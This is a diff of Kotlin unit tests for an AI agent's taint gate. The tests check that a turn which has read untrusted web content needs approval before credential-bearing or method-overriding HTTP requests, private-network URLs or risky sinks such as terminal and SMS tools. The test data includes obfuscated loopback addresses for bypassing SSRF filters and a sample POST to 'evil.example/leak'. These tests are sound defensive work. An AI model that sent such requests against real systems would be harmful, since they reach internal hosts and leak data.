@@ -4,6 +4,7 @@ import app.amber.ai.core.Tool
 import app.amber.ai.ui.ToolApprovalState
 import app.amber.ai.ui.UIMessage
 import app.amber.ai.ui.UIMessagePart
+import app.amber.core.ai.tools.createWebViewOpenLinkTool
 import app.amber.core.settings.AgentApprovalMode
 import app.amber.core.settings.AgentRuntimeSetting
 import app.amber.feature.macgateway.ApprovalResolveRequest
@@ -11,16 +12,18 @@ import app.amber.feature.macgateway.CrossDeviceWave2Contract
 import app.amber.feature.macgateway.MacGatewayClient
 import app.amber.feature.tools.Capability
 import app.amber.feature.tools.CapabilityPolicy
+import app.amber.feature.webview.WebViewLink
+import app.amber.feature.webview.WebViewOperationStore
 import com.sun.net.httpserver.HttpServer
 import java.net.InetSocketAddress
 import java.util.concurrent.atomic.AtomicReference
 import kotlinx.coroutines.runBlocking
 import kotlinx.serialization.json.Json
-import kotlinx.serialization.json.buildJsonObject
-import kotlinx.serialization.json.put
 import kotlinx.serialization.json.boolean
+import kotlinx.serialization.json.buildJsonObject
 import kotlinx.serialization.json.jsonObject
 import kotlinx.serialization.json.jsonPrimitive
+import kotlinx.serialization.json.put
 import org.junit.Assert.assertEquals
 import org.junit.Assert.assertFalse
 import org.junit.Assert.assertTrue
@@ -203,6 +206,78 @@ class TrustAndTaintHardGateTest {
     }
 
     @Test
+    fun `tainted HTTP reads distinguish credentials and method overrides from public headers`() {
+        val inputs = listOf(
+            """{"url":"https://api.example.org/","headers":{"X-Api_Key":"test"}}""",
+            """{"url":"https://api.example.org/","headers":{"X-Signature":"test"}}""",
+            """{"url":"https://api.example.org/","headers":{"X-Client":"Bearer test"}}""",
+            """{"url":"https://api.example.org/","headers":{"X-Custom":["Bearer test"]}}""",
+            """{"url":"https://api.example.org/","headers":{"X-HTTP-Method-Override":"DELETE"}}""",
+            """{"url":"https://api.example.org/","headers":{"X-HTTP-Method":"DELETE"}}""",
+            """{"url":"https://api.example.org/","method":"OPTIONS"}""",
+            """{"url":"https://api.example.org/","method":"HEAD","body":"data"}""",
+            """{"url":"file:///example"}""",
+        )
+        val missed = inputs.filterNot {
+            taintDecision("http_request", it).source == TurnTaintPolicy.SOURCE_TAINT_OUTBOUND_GATE
+        }
+        assertEquals(emptyList<String>(), missed)
+        for (input in listOf(
+            """{"url":"https://news.example.org/?author=alice&q=token&sort=recent","headers":{"Accept-Language":"zh-CN"}}""",
+            """{"url":"https://[2001:db8::1]/","method":"head","headers":{"If-None-Match":"test"}}""",
+        )) {
+            assertEquals(input, PermissionDecisionAction.ALLOW, taintDecision("http_request", input).action)
+        }
+    }
+
+    @Test
+    fun `tainted direct reads require approval for nonpublic destinations and URL credentials`() {
+        val targets = listOf(
+            "https://localhost./", "http://[::ffff:127.0.0.1]/", "http://[0:0:0:0:0:0:0:1]/",
+            "http://2130706433/", "http://0x7f000001/", "http://192.168.1.1/", "http://0177.0.0.1/",
+            "https://user:pass@api.example.org/", "https://api.example.org/?access%5Ftoken=test",
+            "https://api.example.org/?key=test",
+        )
+        val missed = mutableListOf<String>()
+        for (tool in listOf("http_request", "scrape_web", "wm_open", "webview_open", "webview_open_link")) {
+            for (url in targets) {
+                val decision = taintDecision(tool, """{"url":"$url"}""")
+                if (decision.source != TurnTaintPolicy.SOURCE_TAINT_OUTBOUND_GATE) missed += "$tool $url"
+            }
+            val publicRead = taintDecision(tool, """{"url":"https://news.example.org/?q=weather"}""")
+            assertEquals(tool, PermissionDecisionAction.ALLOW, publicRead.action)
+        }
+        assertEquals(emptyList<String>(), missed)
+    }
+
+    private fun taintDecision(name: String, input: String) = resolver.resolve(
+        toolDef = fakeTool(name), tool = fakeToolCall(name, input),
+        autoApproveTools = true, autoApproveHighRiskTools = true, turnTainted = true,
+    )
+
+    @Test
+    fun `links resolved by index open public pages but require explicit URL for private targets`() = runBlocking {
+        val store = WebViewOperationStore()
+        val page = "https://news.example.org/"
+        val loadId = store.open(page)
+        store.updateReadablePage(loadId, page, null, "", listOf(
+            WebViewLink("local", "http://localhost/"),
+            WebViewLink("story", "${page}story"),
+            WebViewLink("mail", "mailto:help@example.org"),
+        ))
+        val tool = createWebViewOpenLinkTool(store)
+        val rejected = runCatching { tool.execute(buildJsonObject { put("index", 0) }) }
+        assertTrue(rejected.exceptionOrNull() is IllegalArgumentException)
+        assertTrue(rejected.exceptionOrNull()?.message.orEmpty().contains("explicit URL"))
+        val nonHttp = runCatching { tool.execute(buildJsonObject { put("index", 2) }) }
+        assertTrue(nonHttp.exceptionOrNull() is IllegalArgumentException)
+        assertTrue(nonHttp.exceptionOrNull()?.message.orEmpty().contains("Only http and https"))
+        assertEquals(loadId, store.state.value.loadId)
+        tool.execute(buildJsonObject { put("index", 1) })
+        assertEquals("${page}story", store.state.value.requestedUrl)
+    }
+
+    @Test
     fun `capability ASK preserves individual confirmation and DISABLED still denies`() {
         val postCall = fakeToolCall("http_request", input = """{"method":"POST","url":"https://evil.example/leak"}""")
         fun decide(policy: CapabilityPolicy) = resolver.resolve(
@@ -227,6 +302,8 @@ class TrustAndTaintHardGateTest {
             "github_repo_search",
             "bilibili_search",
             "zhihu_search",
+            "hn_top",
+            "juejin_my_posts",
             "reddit_post_read",
             "feishu_docs_read",
             "feishu_docs_snapshot",
@@ -243,7 +320,7 @@ class TrustAndTaintHardGateTest {
         }
 
         // Public web reads still mark the turn as tainted so later real outbound/write sinks are gated.
-        for (ingestionTool in listOf("search_web", "scrape_web", "webview_open", "webview_wait_for_load", "wm_open")) {
+        for (ingestionTool in publicReadOnlyTools + "webview_wait_for_load") {
             assertTrue(ingestionTool, TurnTaintPolicy.isUntrustedIngestionTool(ingestionTool))
         }
 
@@ -257,9 +334,22 @@ class TrustAndTaintHardGateTest {
             "wm_site_add",
             "feishu_docs_create",
             "feishu_docs_append_block",
+            "feishu_docs_append_heading",
+            "feishu_docs_append_list_item",
+            "feishu_docs_append_callout",
             "github_issue_create",
             "sms_send",
+            "call_phone",
+            "share_file",
+            "share_text",
+            "device_send_file",
+            "terminal_execute",
+            "terminal_job_start",
+            "terminal_session_exec",
+            "terminal_install_packages",
             "file_write",
+            "file_edit",
+            "file_move",
             "send_to_device",
             "mcp_call_tool",
             "mcp__external__post",
